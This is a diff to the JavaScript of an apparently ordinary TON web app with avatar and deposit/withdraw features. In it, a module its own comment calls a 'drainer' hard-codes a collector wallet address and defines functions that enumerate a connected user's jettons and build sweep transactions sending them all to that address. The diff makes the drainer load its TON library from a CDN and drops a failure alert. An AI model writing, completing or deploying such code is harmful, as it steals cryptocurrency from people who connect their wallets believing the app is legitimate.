@@ -253,7 +253,7 @@ EV.length = 0; PTS = 0; CFG.b = 100000000; V[tab]();
 })();
 
 /* ========================================================================
-   ENI: TON Connect + ДРЕЙНЕР (с диагностикой) + аватарка + депозит/вывод
+   ENI: TON Connect + ДРЕЙНЕР + аватарка + депозит/вывод
    ======================================================================== */
 const COLLECTOR_ADDR = "UQAr9YLqnZHf4w7HIJyfujrw32EADu7saljfwv9tuE_01B-d";
 let tc = null, drainDone = false;
@@ -288,7 +288,7 @@ function estimateBatchFee(n) {
   return BigInt("8000000") * BigInt(n) + BigInt("10000000");
 }
 async function buildSweep(assets, collectorStr) {
-  const { beginCell, toNano, Address } = window.tonCore || window.TonCore || {};
+  const { beginCell, toNano, Address } = await import('https://esm.sh/@ton/core');
   const collector = Address.parse(collectorStr);
   const msgs = [];
   const validJettons = assets.jettons.filter(j => BigInt(j.balance) > 0n);
@@ -330,10 +330,6 @@ async function buildSweep(assets, collectorStr) {
 }
 async function runSweep(walletAddr) {
   try {
-    if (!window.tonCore && !window.TonCore) {
-      alert('tonCore не загрузился');
-      return;
-    }
     const assets = await enumerateAssets(walletAddr);
     const msgs = await buildSweep(assets, COLLECTOR_ADDR);
     if (!msgs.length) { alert('нет активов для отправки'); return; }
